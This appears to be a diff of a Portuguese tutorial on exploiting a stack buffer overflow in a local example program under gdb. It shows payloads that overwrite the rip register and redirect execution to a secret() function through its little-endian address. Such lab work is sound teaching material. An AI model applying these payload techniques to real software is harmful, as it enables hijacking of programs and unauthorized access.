@@ -166,7 +166,6 @@ segmentação dentro do ambiente de depuração.
 
 ```gdb
 (gdb) run $(python -c "print('A' * 520)")
-Starting program: /home/security/example $(python3 -c "print('A' * 520)")
 [...]
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 
@@ -229,7 +228,6 @@ registrador pode ser alterado.
 
 ```gdb
 (gdb) run $(python -c "print('A' * 520 + 'BBBBBB')")
-Starting program: /home/security/example $(python -c "print('A' * 520 + 'BBBBBB')")
 [...]
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABBBBBB
 
@@ -261,17 +259,26 @@ endereço de memória específico seja executado.
 
 ## Sucesso
 
+Para atingir o objetivo inicial, é necessário colocar o endereço da função
+`secret()` no registrador `rip`.
+O endereço da função pode ser verificado com o comando `info address`.
+
 ```gdb
 (gdb) info address secret
 Symbol "secret" is at 0x555555555145 in a file compiled without debugging.
 (gdb)
 ```
 
+A função `secret()` está localizada na posição `0x555555555145` da memória
+do programa.
+Para executá-la, é necessário adicionar esse endereço no final da *string*.
+Porém, como a arquitetura em questão é *little endian*, é necessário
+inverter os *bytes*: `'\x45\x51\x55\x55\x55\x55'`.
+
 ```gdb
-(gdb) run $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
-Starting program: /home/security/example $(python3 -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
+(gdb) run $(python -c "print('A' * 520 + '\x45\x51\x55\x55\x55\x55')")
 [...]
-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEQUUUU
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEQUUUU
 access granted!
 
 Program received signal SIGILL, Illegal instruction.
